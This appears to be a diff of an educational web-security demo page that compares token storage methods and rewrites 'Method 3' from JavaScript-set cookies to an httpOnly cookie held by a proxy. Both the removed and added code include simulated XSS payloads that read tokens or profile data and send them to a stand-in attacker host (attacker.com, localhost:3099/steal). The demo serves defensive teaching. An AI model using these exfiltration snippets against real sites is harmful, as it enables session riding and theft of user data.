@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Method 3 — Client-side Cookie Token Storage</title>
+  <title>Method 3 — httpOnly Cookie via Proxy</title>
   <style>
     *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
 
@@ -27,10 +27,9 @@
       letter-spacing: .05em;
       text-transform: uppercase;
     }
-    .badge-danger  { background: #7f1d1d; color: #fca5a5; }
-    .badge-warning { background: #78350f; color: #fcd34d; }
+    .badge-success { background: #14532d; color: #86efac; }
     .badge-info    { background: #1e3a5f; color: #93c5fd; }
-    .badge-neutral { background: #1e293b; color: #94a3b8; }
+    .badge-warning { background: #78350f; color: #fcd34d; }
 
     header {
       display: flex;
@@ -56,7 +55,7 @@
       padding: 1.25rem;
     }
 
-    .card-danger  { border-color: #7f1d1d; }
+    .card-success { border-color: #14532d; }
     .card-warning { border-color: #78350f; }
 
     label { display: block; font-size: .8rem; color: #94a3b8; margin-bottom: .3rem; }
@@ -72,6 +71,7 @@
       margin-bottom: .75rem;
       outline: none;
     }
+
     input:focus { border-color: #3b82f6; }
 
     button {
@@ -83,7 +83,8 @@
       cursor: pointer;
       transition: opacity .15s;
     }
-    button:hover { opacity: .85; }
+    button:hover    { opacity: .85; }
+    button:disabled { opacity: .4; cursor: default; }
 
     .btn-primary { background: #3b82f6; color: white; }
     .btn-danger  { background: #dc2626; color: white; }
@@ -92,7 +93,7 @@
 
     .row { display: flex; gap: .5rem; flex-wrap: wrap; margin-bottom: .75rem; }
 
-    .mono-box {
+    .token-box {
       background: #0f172a;
       border: 1px solid #334155;
       border-radius: .4rem;
@@ -100,12 +101,13 @@
       font-family: monospace;
       font-size: .72rem;
       word-break: break-all;
-      line-height: 1.5;
+      color: #4ade80;
       min-height: 2.5rem;
+      line-height: 1.5;
     }
 
-    .mono-box.readable { color: #fb923c; }  /* orange — still readable by JS */
-    .mono-box.empty    { color: #64748b; font-style: italic; }
+    .token-box.protected { color: #86efac; }
+    .token-box.empty     { color: #64748b; font-style: italic; }
 
     .log {
       background: #020617;
@@ -120,13 +122,13 @@
       overflow-y: auto;
     }
 
-    .log-entry  { display: flex; gap: .5rem; }
-    .log-time   { color: #475569; flex-shrink: 0; }
-    .log-ok     { color: #4ade80; }
-    .log-err    { color: #f87171; }
-    .log-warn   { color: #fbbf24; }
-    .log-info   { color: #93c5fd; }
-    .log-attack { color: #f87171; font-weight: bold; }
+    .log-entry { display: flex; gap: .5rem; }
+    .log-time  { color: #475569; flex-shrink: 0; }
+    .log-ok    { color: #4ade80; }
+    .log-err   { color: #f87171; }
+    .log-warn  { color: #fbbf24; }
+    .log-info  { color: #93c5fd; }
+    .log-safe  { color: #86efac; font-weight: bold; }
 
     .profile-data {
       background: #0f172a;
@@ -137,54 +139,43 @@
     }
     .profile-data strong { color: #93c5fd; }
 
+    .xss-result {
+      margin-top: .75rem;
+      padding: .75rem;
+      background: #052e16;
+      border: 1px solid #14532d;
+      border-radius: .4rem;
+      font-family: monospace;
+      font-size: .78rem;
+      color: #86efac;
+      display: none;
+    }
+
+    .flow-diagram {
+      background: #0f172a;
+      border-radius: .4rem;
+      padding: .75rem;
+      font-family: monospace;
+      font-size: .75rem;
+      line-height: 1.9;
+      color: #94a3b8;
+    }
+
+    .flow-diagram .highlight { color: #86efac; font-weight: bold; }
+    .flow-diagram .dim       { color: #475569; }
+
     .attack-result {
       margin-top: .75rem;
       padding: .75rem;
-      background: #2d0a0a;
-      border: 1px solid #7f1d1d;
+      background: #2d1a00;
+      border: 1px solid #78350f;
       border-radius: .4rem;
       font-family: monospace;
       font-size: .78rem;
       word-break: break-all;
-      color: #fca5a5;
-      display: none;
-    }
-
-    .comparison {
-      display: grid;
-      grid-template-columns: 1fr 1fr;
-      gap: .75rem;
-      margin-top: .75rem;
-    }
-
-    .comparison-col {
-      background: #0f172a;
-      border-radius: .4rem;
-      padding: .75rem;
-    }
-
-    .comparison-col h3 {
-      font-size: .78rem;
-      font-weight: 600;
-      margin-bottom: .5rem;
-    }
-
-    .comparison-col pre {
-      font-size: .7rem;
-      color: #94a3b8;
-      line-height: 1.6;
-      white-space: pre-wrap;
-    }
-
-    .verdict {
-      margin-top: .75rem;
-      padding: .6rem .75rem;
-      background: #2d1000;
-      border: 1px solid #78350f;
-      border-radius: .4rem;
-      font-size: .8rem;
       color: #fcd34d;
-      line-height: 1.5;
+      display: none;
+      line-height: 1.6;
     }
 
     .note {
@@ -200,12 +191,12 @@
 
 <header>
   <div>
-    <h1>Method 3 — Client-side Cookie</h1>
+    <h1>Method 3 — Proxy Server with httpOnly Cookie</h1>
     <p style="font-size:.85rem; color:#94a3b8; margin-top:.3rem">
-      Token stored in a cookie set by JavaScript. Commonly mistaken as "more secure than localStorage".
+      SPA talks to a proxy. JWT is stored server-side. Browser only holds an httpOnly session cookie.
     </p>
   </div>
-  <span class="badge badge-danger">Still Vulnerable to XSS</span>
+  <span class="badge badge-success">Token not accessible by JS</span>
 </header>
 
 <div class="grid">
@@ -213,7 +204,7 @@
   <!-- LEFT: Login & Profile -->
   <div style="display:flex; flex-direction:column; gap:1.25rem;">
 
-    <div class="card">
+    <div class="card" id="login-card">
       <h2>Login</h2>
       <label>Username</label>
       <input type="text" id="username" value="alice" />
@@ -223,11 +214,10 @@
         <button class="btn-primary" onclick="login()">Login</button>
       </div>
       <p class="note">
-        On login, the JWT is stored via
-        <strong><code>document.cookie = 'access_token=...'</code></strong>.
-        Because the cookie is set by JavaScript, it <strong>cannot</strong> have
-        the <code>HttpOnly</code> flag — that flag can only be set by the server
-        via a <code>Set-Cookie</code> response header.
+        On login, credentials go to the <strong>proxy</strong> (same origin).
+        The proxy fetches the JWT from the real API, stores it in server memory,
+        and sends back only an <strong>httpOnly session cookie</strong>.
+        The JWT never reaches this page.
       </p>
     </div>
 
@@ -250,95 +240,84 @@
   <div style="display:flex; flex-direction:column; gap:1.25rem;">
 
     <div class="card">
+      <h2>Request Flow</h2>
+      <div class="flow-diagram">
+        <span class="dim">Browser</span> → <span class="highlight">POST /login</span> → <span class="dim">Proxy :3013</span><br>
+        <span class="dim">          </span>   <span class="highlight">→ fetch /auth/login</span> → <span class="dim">API :3010</span><br>
+        <span class="dim">          </span>   <span class="highlight">← { token: "eyJ..." }</span><br>
+        <span class="dim">          </span>   <span class="highlight">store token in sessionStore Map</span><br>
+        <span class="dim">Browser</span> <span class="highlight">← Set-Cookie: session_id=uuid; HttpOnly</span><br>
+        <br>
+        <span class="dim">Browser</span> → <span class="highlight">GET /api/profile</span> (cookie sent auto)<br>
+        <span class="dim">          </span>   <span class="highlight">look up token by session_id</span><br>
+        <span class="dim">          </span>   <span class="highlight">→ GET /api/profile</span> + Bearer token<br>
+        <span class="dim">Browser</span> <span class="highlight">← profile data</span>
+      </div>
+    </div>
+
+    <div class="card">
       <h2>Cookie Inspector</h2>
       <p class="note" style="margin-bottom:.75rem;">
-        After login, read the token back via <code>document.cookie</code> —
-        the same API an XSS attacker would use. The cookie is
-        <strong>not HttpOnly</strong> because JavaScript set it.
+        After login, the proxy sets an <strong>httpOnly cookie</strong>.
+        The value below is what <code>document.cookie</code> returns from JavaScript —
+        httpOnly cookies are deliberately hidden from it.
       </p>
-      <label>document.cookie → access_token</label>
-      <div class="mono-box empty" id="cookie-display">No token stored</div>
+      <label>document.cookie (visible to JS)</label>
+      <div class="token-box" id="cookie-display"></div>
       <div class="row" style="margin-top:.75rem;">
         <button class="btn-ghost btn-sm" onclick="refreshCookieDisplay()">Refresh</button>
       </div>
-      <div class="verdict" id="httponly-verdict" style="display:none;">
-        This cookie was set by JavaScript, so it has <strong>no HttpOnly flag</strong>.
-        It is fully readable via <code>document.cookie</code> — identical exposure to localStorage.
-      </div>
+      <p class="note" style="margin-top:.5rem;">
+        The <strong>session_id</strong> cookie will not appear here.
+        Only the browser kernel sends it — JavaScript cannot read or steal it.
+      </p>
     </div>
 
-    <div class="card card-warning">
-      <h2>Why Moving to Cookies Alone Doesn't Help</h2>
-      <div class="comparison">
-        <div class="comparison-col">
-          <h3 style="color:#f87171;">Method 1 — localStorage</h3>
-          <pre>// Store
-localStorage.setItem(
-  'access_token', token
-);
-
-// Read (XSS)
-localStorage.getItem(
-  'access_token'
-); // → eyJ...</pre>
-        </div>
-        <div class="comparison-col">
-          <h3 style="color:#fb923c;">Method 3 — JS Cookie</h3>
-          <pre>// Store
-document.cookie =
-  'access_token=' + token;
-
-// Read (XSS)
-document.cookie
-  .match(/access_token=([^;]+)/)
-  ?.[1]; // → eyJ...</pre>
-        </div>
-      </div>
-      <div class="verdict" style="margin-top:.75rem;">
-        Both are readable by any JavaScript on the page.
-        The storage mechanism differs; the attack surface does not.
-        The only cookie that resists XSS is one set by the server with
-        <code>HttpOnly</code> — which is exactly what Method 2 does.
-      </div>
-    </div>
-
-    <div class="card card-danger">
-      <h2>XSS Attack Simulation <span class="badge badge-danger">Demo</span></h2>
+    <div class="card card-success">
+      <h2>XSS Attack Simulation <span class="badge badge-success">Protected</span></h2>
       <p class="note" style="margin-bottom:.75rem;">
-        An injected script reads the token from the cookie, then exfiltrates it:
+        Same attack as Method 1 — an injected script tries to steal credentials:
       </p>
       <pre style="background:#0f172a; padding:.75rem; border-radius:.4rem; font-size:.75rem; color:#fca5a5; line-height:1.6; margin-bottom:.75rem; overflow-x:auto;"
 ><code>// Injected attacker script
-const token = document.cookie
-  .match(/access_token=([^;]+)/)?.[1];
-fetch('http://localhost:3099/steal', {
-  method: 'POST',
-  body: JSON.stringify({ token })
-});</code></pre>
-      <button class="btn-danger" onclick="simulateXss()">Run Simulated XSS</button>
-      <div class="attack-result" id="attack-result"></div>
+const stolen = localStorage.getItem('access_token'); // undefined
+const cookies = document.cookie; // "" — httpOnly hidden
+fetch('https://attacker.com/steal?t=' + stolen);</code></pre>
+      <button class="btn-ghost" onclick="simulateXss()">Run Simulated XSS</button>
+      <div class="xss-result" id="xss-result"></div>
+    </div>
+
+    <div class="card card-warning">
+      <h2>Session Riding Attack <span class="badge badge-warning">Still Vulnerable</span></h2>
+      <p class="note" style="margin-bottom:.75rem;">
+        The token can't be stolen, but XSS can still <em>use</em> the session.
+        The browser sends the httpOnly cookie automatically on same-origin requests,
+        so an injected script can call the proxy as the authenticated user and
+        exfiltrate the response:
+      </p>
+      <pre style="background:#0f172a; padding:.75rem; border-radius:.4rem; font-size:.75rem; color:#fbbf24; line-height:1.6; margin-bottom:.75rem; overflow-x:auto;"
+><code>// Injected attacker script — cookie sent automatically, no token needed
+fetch('/api/profile', { credentials: 'include' })
+  .then(r => r.json())
+  .then(data => fetch('http://localhost:3099/steal-data', {
+    method: 'POST', body: JSON.stringify(data)
+  }));</code></pre>
+      <button class="btn-danger" onclick="simulateSessionRiding()">Run Session Riding Attack</button>
+      <div class="attack-result" id="riding-result"></div>
+      <p class="note" style="margin-top:.75rem;">
+        <strong>Mitigations:</strong> Content Security Policy (restrict which origins
+        JS can fetch), CSRF tokens (a readable cookie checked by the proxy ensures
+        the request came from a trusted script, not an injected one).
+      </p>
     </div>
 
   </div>
 </div>
 
 <script>
-  const API = 'http://localhost:3010';
-  const ATTACKER = 'http://localhost:3099';
+  // Note: all API calls go to the proxy on the same origin (no CORS needed)
+  // The proxy is what communicates with the real API using the stored JWT
 
-  // --- Cookie helpers ---
-  function setCookie(name, value, maxAgeSeconds) {
-    document.cookie = `${name}=${value}; path=/; max-age=${maxAgeSeconds}`;
-    // Note: no HttpOnly here — JavaScript cannot set that flag.
-    // No Secure either since this is a localhost demo.
-  }
-
-  function getCookie(name) {
-    const match = document.cookie.match(new RegExp(`(?:^|;\\s*)${name}=([^;]+)`));
-    return match ? match[1] : null;
-  }
-
-  // --- UI helpers ---
   function log(message, type = 'info') {
     const el = document.getElementById('log');
     const time = new Date().toLocaleTimeString();
@@ -350,18 +329,15 @@ fetch('http://localhost:3099/steal', {
   }
 
   function refreshCookieDisplay() {
-    const token = getCookie('access_token');
     const el = document.getElementById('cookie-display');
-    if (token) {
-      el.textContent = token;
-      el.classList.remove('empty');
-      el.classList.add('readable');
-      document.getElementById('httponly-verdict').style.display = 'block';
+    const visible = document.cookie;
+
+    if (visible && visible.trim()) {
+      el.textContent = visible;
+      el.classList.remove('empty', 'protected');
     } else {
-      el.textContent = 'No token stored';
+      el.textContent = '(empty string) — httpOnly cookies are not shown here';
       el.classList.add('empty');
-      el.classList.remove('readable');
-      document.getElementById('httponly-verdict').style.display = 'none';
     }
   }
 
@@ -369,12 +345,13 @@ fetch('http://localhost:3099/steal', {
     const username = document.getElementById('username').value;
     const password = document.getElementById('password').value;
 
-    log(`POST ${API}/auth/login`, 'info');
+    log('POST /login → proxy (same origin, no CORS)', 'info');
 
     try {
-      const res = await fetch(`${API}/auth/login`, {
+      const res = await fetch('/login', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
+        credentials: 'include', // ensures cookies are sent/received
         body: JSON.stringify({ username, password }),
       });
 
@@ -385,10 +362,9 @@ fetch('http://localhost:3099/steal', {
         return;
       }
 
-      // Store the JWT in a client-side cookie
-      setCookie('access_token', data.token, 60 * 60);
-      log('Login success — JWT stored in document.cookie (no HttpOnly flag)', 'ok');
-      log('⚠ document.cookie can be read by any JS on this page', 'warn');
+      log('Login success — proxy stored JWT server-side', 'ok');
+      log('✓ Browser received httpOnly session cookie (not visible to JS)', 'safe');
+      log('✓ No token in response body — localStorage is empty', 'safe');
 
       refreshCookieDisplay();
       document.getElementById('profile-card').style.display = '';
@@ -400,28 +376,21 @@ fetch('http://localhost:3099/steal', {
   }
 
   async function fetchProfile() {
-    const token = getCookie('access_token');
-
-    if (!token) {
-      log('No token in cookie — please log in first', 'err');
-      return;
-    }
-
-    log(`GET ${API}/api/profile — reading token from document.cookie`, 'info');
+    log('GET /api/profile → proxy (browser sends cookie automatically)', 'info');
 
     try {
-      const res = await fetch(`${API}/api/profile`, {
-        headers: { 'Authorization': `Bearer ${token}` },
+      const res = await fetch('/api/profile', {
+        credentials: 'include',
       });
 
       const data = await res.json();
 
       if (!res.ok) {
-        log(`Profile fetch failed: ${data.error}`, 'err');
+        log(`Failed: ${data.error}`, 'err');
         return;
       }
 
-      log('Profile data received', 'ok');
+      log('Profile data received — proxy forwarded request using stored JWT', 'ok');
 
       document.getElementById('profile-data').innerHTML = `
         <strong>Name:</strong> ${data.name}<br>
@@ -435,49 +404,78 @@ fetch('http://localhost:3099/steal', {
     }
   }
 
-  async function simulateXss() {
-    // This is exactly what an injected attacker script would do —
-    // read document.cookie, same as any JS on the page can
-    const token = getCookie('access_token');
-    const resultEl = document.getElementById('attack-result');
+  async function simulateSessionRiding() {
+    const resultEl = document.getElementById('riding-result');
 
-    if (!token) {
+    log('💀 [XSS] Injected script: fetch("/api/profile", { credentials: "include" })', 'warn');
+    log('💀 [XSS] Browser sends httpOnly cookie automatically — proxy accepts it', 'warn');
+
+    try {
+      // Step 1: use the active session to call the proxy (cookie sent automatically)
+      const profileRes = await fetch('/api/profile', { credentials: 'include' });
+
+      if (!profileRes.ok) {
+        log('💀 [XSS] Session riding failed — not logged in', 'warn');
+        resultEl.style.display = 'block';
+        resultEl.textContent = '⚠ Not logged in — log in first, then run the attack.';
+        return;
+      }
+
+      const profileData = await profileRes.json();
+      log('💀 [XSS] Profile data received via session — now exfiltrating to attacker...', 'warn');
+
+      // Step 2: send the stolen data to the attacker server
+      await fetch('http://localhost:3099/steal-data', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          source:    'method3-session-riding',
+          origin:    location.href,
+          userAgent: navigator.userAgent,
+          data:      profileData,
+        }),
+      });
+
+      log('💀 [XSS] Data exfiltrated — token was never stolen, but data was', 'warn');
+      log('⚠ The httpOnly cookie protected the token, not the session', 'warn');
+
       resultEl.style.display = 'block';
-      resultEl.textContent = '⚠ No token found — log in first, then run the attack.';
-      return;
+      resultEl.innerHTML = `
+        <strong>💀 Data exfiltrated via session riding (no token theft needed):</strong><br><br>
+        name: ${profileData.name}<br>
+        username: ${profileData.username}<br>
+        role: ${profileData.role}<br>
+        message: ${profileData.message}<br><br>
+        <span style="color:#fb923c;">View at <a href="http://localhost:3099" target="_blank" style="color:#fcd34d;">http://localhost:3099</a> → XSS Stolen tab</span>
+      `;
+
+    } catch (err) {
+      log(`Session riding error: ${err.message}`, 'err');
     }
+  }
 
-    log('💀 [XSS] Reading token via: document.cookie.match(/access_token=([^;]+)/)', 'attack');
-    log('💀 [XSS] Exfiltrating to attacker server...', 'attack');
+  function simulateXss() {
+    // This is exactly what an injected attacker script would run
+    const fromLocalStorage = localStorage.getItem('access_token'); // undefined
+    const fromCookies = document.cookie; // empty — httpOnly is hidden
 
-    await fetch(`${ATTACKER}/steal`, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({
-        token,
-        origin:    location.href,
-        userAgent: navigator.userAgent,
-      }),
-    });
+    log('💀 [XSS] Injected script: localStorage.getItem("access_token") → ' + fromLocalStorage, 'warn');
+    log('💀 [XSS] Injected script: document.cookie → "' + fromCookies + '"', 'warn');
+    log('✓ Nothing to steal — attack failed to obtain any credentials', 'safe');
 
-    log('💀 [XSS] Token sent to http://localhost:3099 — check the attacker dashboard', 'attack');
-
+    const resultEl = document.getElementById('xss-result');
     resultEl.style.display = 'block';
     resultEl.innerHTML = `
-      <strong>💀 Token exfiltrated via document.cookie (same result as localStorage):</strong><br><br>
-      ${token}<br><br>
-      <span style="color:#f87171;">View stolen tokens at
-        <a href="http://localhost:3099" target="_blank" style="color:#fca5a5;">http://localhost:3099</a>
-      </span>
+      <strong>✓ Attack result: nothing stolen</strong><br><br>
+      localStorage.getItem('access_token') → <em>${fromLocalStorage ?? 'undefined'}</em><br>
+      document.cookie → "<em>${fromCookies || ''}</em>"<br><br>
+      The JWT was never sent to the browser. The httpOnly cookie is
+      invisible to JavaScript. There is nothing here to exfiltrate.
     `;
   }
 
   // Initialize
   refreshCookieDisplay();
-  if (getCookie('access_token')) {
-    document.getElementById('profile-card').style.display = '';
-    log('Existing token found in cookie from previous session', 'warn');
-  }
 </script>
 
 </body>
